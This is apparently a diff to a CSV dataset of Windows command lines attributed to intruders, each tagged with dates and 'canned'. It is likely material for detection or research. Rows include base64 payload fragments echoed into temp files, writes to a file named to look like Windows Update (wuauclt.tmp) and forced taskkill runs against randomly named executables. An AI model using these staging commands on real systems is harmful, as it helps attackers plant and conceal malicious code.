 cmd /c >>C:\Windows\Temp\csadm.b64 echo AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA==,other,1,1,2026-12-28,2026-12-28,canned
@@ -10528,6 +10535,8 @@ echo T1JfTk9fTkVUV09SSwBLRVJCX0xPQ0FMAFJFQUwASU5JVElBTABfTlRMTV9TVVBQTEVNRU5UQUx
 echo T483456> C:/ProgramData/wuauclt.tmp,other,1,1,2026-12-28,2026-12-28,canned
 echo T483604> C:/ProgramData/wuauclt.tmp,other,1,1,2026-12-28,2026-12-28,canned
 echo T502029> C:/ProgramData/wuauclt.tmp,other,1,1,2026-12-28,2026-12-28,canned
+echo T503831> C:/ProgramData/wuauclt.tmp,other,1,1,2026-12-29,2026-12-29,canned
+echo T505631> C:/ProgramData/wuauclt.tmp,other,1,1,2026-12-29,2026-12-29,canned
 echo TEST123,other,1,1,2026-12-27,2026-12-27,canned
 echo TInDSInPD07yhcBBi0AIRYtADA9I8onC99KA5mAPhBYBAABEOcZ8ecdDDP////9EjWb/hfYPjm4BAAAx9kGDxAHrKWYPH0QAAEhjQyRmQYkMQEiJwkiDxgFEieCDwgEp8IlTJIXAD46VAAAAD7cMd2aFyQ+EiAAAAItDCPbEQHUIi1MkOVMofsxMiwP2xCB0uEyJwujQWQAAi1Mk67cPHwBBKfBEiUMM9sQED4XIAAAAQYP,other,1,1,2026-12-28,2026-12-28,canned
 echo TMP=%TEMP%,other,1,1,2026-12-28,2026-12-28,canned
@@ -11899,6 +11908,7 @@ taskkill /F /PID 11188,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 11192 /PID 10308 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 11216 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 11240 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
+taskkill /F /PID 11252 >nul 2>&1,other,1,1,2026-12-29,2026-12-29,canned
 taskkill /F /PID 11320 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 11328 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 11344 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
@@ -11978,6 +11988,7 @@ taskkill /F /PID 6980 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 7036 /PID 12604 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 7064 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 7084 /PID 8072 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
+taskkill /F /PID 7132 >nul 2>&1,other,1,1,2026-12-29,2026-12-29,canned
 taskkill /F /PID 7156 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 7184 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 7224 /PID 9140 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
@@ -11997,6 +12008,7 @@ taskkill /F /PID 7984 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 8004 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 8048 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 8076 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
+taskkill /F /PID 8232 >nul 2>&1,other,1,1,2026-12-29,2026-12-29,canned
 taskkill /F /PID 8268 /PID 7244 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 8284 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 8336 /PID 5000 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
@@ -12019,6 +12031,7 @@ taskkill /F /PID 9400 & echo END 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 9428 /PID 11040 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 9432 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 9464 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
+taskkill /F /PID 9496 >nul 2>&1,other,1,1,2026-12-29,2026-12-29,canned
 taskkill /F /PID 9548 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 9576 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 9580 /PID 12456 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
@@ -12040,6 +12053,7 @@ taskkill /f /im ps64.exe,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w0151c.exe >nul 2>&1,other,1,1,2026-12-23,2026-12-23,canned
 taskkill /f /im w0193d.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im w01954.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
+taskkill /f /im w02b47.exe >nul 2>&1,other,1,1,2026-12-29,2026-12-29,canned
 taskkill /f /im w033af.exe >nul 2>&1,other,1,1,2026-12-23,2026-12-23,canned
 taskkill /f /im w036b0.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im w05ee8.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
@@ -12104,7 +12118,6 @@ taskkill /f /im w6df6c.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im w73744.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im w75102.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w76079.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
-taskkill /f /im w784a9.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w7c77d.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w7cd1f.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w7d249.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
@@ -12112,6 +12125,7 @@ taskkill /f /im w7d585.exe >nul 2>&1,other,1,1,2026-12-26,2026-12-26,canned
 taskkill /f /im w7eddc.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w828ae.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w82f51.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
+taskkill /f /im w87cb4.exe >nul 2>&1,other,1,1,2026-12-29,2026-12-29,canned
 taskkill /f /im w8849a.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im w8a307.exe >nul 2>&1,other,1,1,2026-12-26,2026-12-26,canned
 taskkill /f /im w8c4a6.exe >nul 2>&1,other,1,1,2026-12-26,2026-12-26,canned
@@ -12122,6 +12136,7 @@ taskkill /f /im w94f85.exe >nul 2>&1,other,1,1,2026-12-26,2026-12-26,canned
 taskkill /f /im w952f0.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im w95381.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w9769b.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
+taskkill /f /im w99373.exe >nul 2>&1,other,1,1,2026-12-29,2026-12-29,canned
 taskkill /f /im w9ead0.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im w9f48e.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im wa1d85.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
